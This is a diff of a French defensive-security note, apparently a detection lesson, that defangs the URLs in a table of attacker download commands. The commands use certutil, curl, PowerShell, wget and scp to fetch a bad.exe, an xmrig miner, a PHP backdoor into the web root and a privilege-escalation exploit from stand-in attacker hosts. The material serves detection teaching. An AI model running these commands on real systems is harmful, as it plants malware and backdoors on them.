@@ -23,13 +23,13 @@ Sous Windows, le premier téléchargement est souvent l'**implant de commande et
 
 | Système | Méthode | Commande |
 | --- | --- | --- |
-| Windows | certutil | `certutil.exe -urlcache -f https://blackhat.thm/bad.exe good.exe` |
-| Windows | curl | `curl.exe https://blackhat.thm/bad.exe -o good.exe` (Windows 10 et suivants) |
-| Windows | PowerShell | `powershell -c "Invoke-WebRequest -Uri 'https://blackhat.thm/bad.exe' -OutFile 'good.exe'"` |
+| Windows | certutil | `certutil.exe -urlcache -f hxxps[://]blackhat[.]thm/bad.exe good.exe` |
+| Windows | curl | `curl.exe hxxps[://]blackhat[.]thm/bad.exe -o good.exe` (Windows 10 et suivants) |
+| Windows | PowerShell | `powershell -c "Invoke-WebRequest -Uri 'hxxps[://]blackhat[.]thm/bad.exe' -OutFile 'good.exe'"` |
 | Windows | Interface | Copier-coller par la session RDP, ou téléchargement par le navigateur. |
 | Windows | Autres binaires | Voir la cheat sheet [LOLBins Windows](../../02-outils/lolbins-windows.md) : variantes de certutil, PowerShell, mshta, rundll32, et leurs requêtes Splunk. |
-| Linux | wget | `wget https://github.com/xmrig/[...]/xmrig-x64.tar.gz -O /tmp/miner.tar.gz` |
-| Linux | curl | `curl --output /var/www/html/backdoor.php "https://pastebin.thm/yTg0Ah6a"` |
+| Linux | wget | `wget hxxps[://]github[.]com/xmrig/[...]/xmrig-x64.tar.gz -O /tmp/miner.tar.gz` |
+| Linux | curl | `curl --output /var/www/html/backdoor.php "hxxps[://]pastebin[.]thm/yTg0Ah6a"` |
 | Linux | SSH | `scp kali@c2server:/home/kali/cve-2021-4034.sh /tmp/cve-2021-4034.sh` (ou SFTP) |
 
 ## Ce qu'on observe
